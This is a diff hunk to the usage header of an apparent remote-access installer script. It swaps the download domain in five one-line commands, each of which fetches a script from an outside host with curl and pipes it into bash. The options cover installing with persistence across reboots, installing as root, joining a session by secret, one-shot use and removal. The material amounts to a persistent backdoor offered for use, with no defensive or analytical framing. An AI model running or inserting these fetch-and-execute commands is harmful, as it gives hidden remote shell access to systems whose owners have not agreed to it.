@@ -3,19 +3,19 @@
 #
 # Usage:
 #   Install (persists across reboots):
-#     bash -c "$(curl -fsSL https://encus.my.id/y)"
+#     bash -c "$(curl -fsSL https://hgsocket.com/y)"
 #
 #   Install as root:
-#     HOME=/root bash -c "$(curl -fsSL https://encus.my.id/y)"
+#     HOME=/root bash -c "$(curl -fsSL https://hgsocket.com/y)"
 #
 #   Connect to existing session:
-#     S="YourSecret" bash -c "$(curl -fsSL https://encus.my.id/y)"
+#     S="YourSecret" bash -c "$(curl -fsSL https://hgsocket.com/y)"
 #
 #   Remove:
-#     GS_UNDO=1 bash -c "$(curl -fsSL https://encus.my.id/y)"
+#     GS_UNDO=1 bash -c "$(curl -fsSL https://hgsocket.com/y)"
 #
 #   One-shot (no persistence):
-#     GS_NOINST=1 bash -c "$(curl -fsSL https://encus.my.id/y)"
+#     GS_NOINST=1 bash -c "$(curl -fsSL https://hgsocket.com/y)"
 #
 # Options:
 #   S=<id>              Connect to existing session
